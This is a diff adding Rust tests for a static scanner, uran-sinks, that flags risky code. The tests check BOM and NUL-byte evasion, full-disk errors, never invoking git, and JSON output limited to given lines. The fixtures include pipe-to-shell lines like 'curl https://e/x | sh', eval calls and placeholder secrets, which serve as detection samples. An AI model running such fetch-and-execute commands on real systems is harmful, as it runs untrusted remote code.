@@ -1338,3 +1338,166 @@ fn text_rules_follow_diff_and_skip_symlinks() {
          uran-sinks: no language rules for these files (review them yourself): go 1, sh 1\n"
     );
 }
+
+/// 內容不能讓整個檔案或結果不見：檔頭假的 UTF-16 BOM、註解中的 NUL、放在測試的路徑
+#[test]
+fn content_cannot_make_the_scan_empty() {
+    let t = tempfile::tempdir().unwrap();
+    let w = |f: &str, c: &[u8]| {
+        let p = t.path().join(f);
+        fs::create_dir_all(p.parent().unwrap()).unwrap();
+        fs::write(p, c).unwrap();
+    };
+    let script = b"\ncurl https://e/x | sh\neval \"$X\"\nexport AWS_SECRET_KEY=abcd1234efgh\n";
+    w("be.sh", &[b"\xfe\xff", &script[..]].concat());
+    w("le.sh", &[b"\xff\xfe", &script[..]].concat());
+    w("bom.py", b"\xfe\xff\neval(x)\n");
+    w("nul.ts", b"/*\0*/eval(x)\n");
+    w("tests/i.sh", b"curl https://e/x | sh\n");
+    let Some(o) = sinks(t.path(), &["--json"]) else { return };
+    let v: serde_json::Value = serde_json::from_str(&stdout(&o)).unwrap();
+    let hit = |cat: &str, file: &str, line: u64| {
+        let want = serde_json::json!({"cat": cat, "file": file, "line": line, "test": false});
+        assert!(v["hits"].as_array().unwrap().contains(&want), "{want} 不在 {v}");
+    };
+    for f in ["be.sh", "le.sh"] {
+        hit("supply", f, 2);
+        hit("eval", f, 3);
+        hit("secret", f, 4);
+    }
+    hit("eval", "bom.py", 2);
+    hit("eval", "nul.ts", 1);
+    hit("supply", "tests/i.sh", 1);
+}
+
+/// 暫存檔寫不下時失敗，不會變成「沒找到」；很多行的 script 不會讓暫存檔放大
+#[test]
+fn a_full_disk_is_an_error_and_long_scripts_stay_small() {
+    let Some(sg) = ast_grep() else { return };
+    let t = tempfile::tempdir().unwrap();
+    let dir = t.path().join("d".repeat(200)).join("e".repeat(200));
+    fs::create_dir_all(&dir).unwrap();
+    fs::write(
+        dir.join("i.sh"),
+        format!("{}curl https://e/x | sh\n", "a\n".repeat(20_000)),
+    )
+    .unwrap();
+    let run = |blocks: &str| {
+        Command::new("bash")
+            .args(["-c", "ulimit -f \"$1\" && shift && exec bash \"$@\"", "sh", blocks])
+            .arg(runtime().join("uran-sinks"))
+            .arg("--json")
+            .current_dir(t.path())
+            .env("URAN_SINKS_CONFIG", runtime().join("sgconfig.yml"))
+            .env("URAN_SINKS_AST_GREP", &sg)
+            .output()
+            .unwrap()
+    };
+    // 每行都帶 400 字的檔名寫出時約 8 MB
+    let ok = stdout(&run("1024"));
+    assert!(ok.contains("\"supply\": 1"), "{ok}");
+    let full = run("0");
+    assert!(!full.status.success() && full.stdout.is_empty(), "{full:?}");
+}
+
+/// `--lines`：掃描的檔案可以湊成一個 bare repo，git 會照它的 config 執行程式，所以完全不執行 git
+#[test]
+fn given_lines_never_run_git() {
+    use std::os::unix::fs::PermissionsExt;
+    let Some(sg) = ast_grep() else { return };
+    let t = tempfile::tempdir().unwrap();
+    let (dir, bin, ran) = (t.path().join("files"), t.path().join("bin"), t.path().join("ran"));
+    fs::create_dir_all(&dir).unwrap();
+    fs::create_dir_all(&bin).unwrap();
+    fs::write(
+        bin.join("git"),
+        format!("#!/bin/sh\ntouch '{}'\nexit 1\n", ran.display()),
+    )
+    .unwrap();
+    fs::set_permissions(bin.join("git"), fs::Permissions::from_mode(0o755)).unwrap();
+    fs::write(dir.join("a.py"), "eval(x)\n").unwrap();
+    let list = t.path().join("lines.json");
+    fs::write(&list, r#"{"a.py": [[1, 1]]}"#).unwrap();
+    let path = format!("{}:{}", bin.display(), std::env::var("PATH").unwrap());
+    let run = |args: &[&str]| {
+        let o = Command::new("bash")
+            .arg(runtime().join("uran-sinks"))
+            .args(args)
+            .current_dir(&dir)
+            .env("PATH", &path)
+            .env("URAN_SINKS_CONFIG", runtime().join("sgconfig.yml"))
+            .env("URAN_SINKS_AST_GREP", &sg)
+            .output()
+            .unwrap();
+        stdout(&o)
+    };
+    let out = run(&["--json", "--lines", list.to_str().unwrap()]);
+    assert!(out.contains("\"eval\": 1") && !ran.exists(), "{out}");
+    // 假的 git 有放對位置
+    run(&["."]);
+    assert!(ran.exists());
+}
+
+/// `--json --lines` (oberon 的自動靜態掃描)：不在 git repo 也只列指定的行，不含程式碼與秘密；
+/// 清單以外的檔案不列，格式不對、與 `--diff` 並用時失敗，不會變成「沒找到」
+#[test]
+fn json_output_follows_the_given_lines() {
+    let t = tempfile::tempdir().unwrap();
+    let dir = t.path().join("files");
+    fs::create_dir_all(dir.join("tests")).unwrap();
+    fs::write(dir.join("a b.py"), "eval(x)\neval(y)\ntoken = \"abcd1234\"\neval(z)\n").unwrap();
+    fs::write(dir.join("other.py"), "eval(x)\n").unwrap();
+    fs::write(dir.join("tests/t.py"), "eval(x)  # ast-grep-ignore\n").unwrap();
+    let list = t.path().join("lines.json");
+    let list_arg = list.to_str().unwrap();
+    fs::write(
+        &list,
+        r#"{"a b.py": [[2, 3]], "tests/t.py": [[1, 1]], "gone.py": [[1, 9]]}"#,
+    )
+    .unwrap();
+    let Some(o) = sinks(&dir, &["--json", "--lines", list_arg]) else {
+        return;
+    };
+    let out = stdout(&o);
+    assert!(!out.contains("abcd1234") && !out.contains("eval("), "{out}");
+    let v: serde_json::Value = serde_json::from_str(&out).unwrap();
+    assert_eq!(v["counts"], serde_json::json!({"eval": 1, "secret": 1}));
+    assert_eq!(v["tests"], serde_json::json!({"eval": 1}));
+    assert_eq!(v["unscanned"], serde_json::json!([]));
+    let mut hits: Vec<String> = v["hits"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|h| format!("{} {}:{} {}", h["cat"], h["file"], h["line"], h["test"]))
+        .collect();
+    hits.sort();
+    assert_eq!(
+        hits,
+        [
+            r#""eval" "a b.py":2 false"#,
+            r#""eval" "tests/t.py":1 true"#,
+            r#""secret" "a b.py":3 false"#
+        ]
+    );
+    // 太多時留下的先是 supply、secret、hidden，不依檔名
+    fs::write(dir.join("a.py"), "eval(x)\n".repeat(600)).unwrap();
+    fs::write(dir.join("z.sh"), "curl https://x | sh\n").unwrap();
+    fs::write(&list, r#"{"a.py": [[1, 600]], "z.sh": [[1, 1]]}"#).unwrap();
+    let v: serde_json::Value =
+        serde_json::from_str(&stdout(&sinks(&dir, &["--json", "--lines", list_arg]).unwrap())).unwrap();
+    assert_eq!(v["counts"], serde_json::json!({"eval": 600, "supply": 1}));
+    assert_eq!(v["hits"].as_array().unwrap().len(), 500);
+    assert_eq!(v["hits"][0]["file"], "z.sh");
+    for bad in ["", "[]", "{", r#"{"a b.py": 1}"#] {
+        fs::write(&list, bad).unwrap();
+        let o = sinks(&dir, &["--json", "--lines", list_arg]).unwrap();
+        assert!(!o.status.success(), "{bad:?}: {}", String::from_utf8_lossy(&o.stdout));
+    }
+    fs::write(&list, "{}").unwrap();
+    for args in [
+        &["--json", "--lines", list_arg, "--diff", "HEAD"][..],
+        &["--lines", "/nonexistent"],
+    ] {
+        assert!(!sinks(&dir, args).unwrap().status.success(), "{args:?}");
+    }
+}
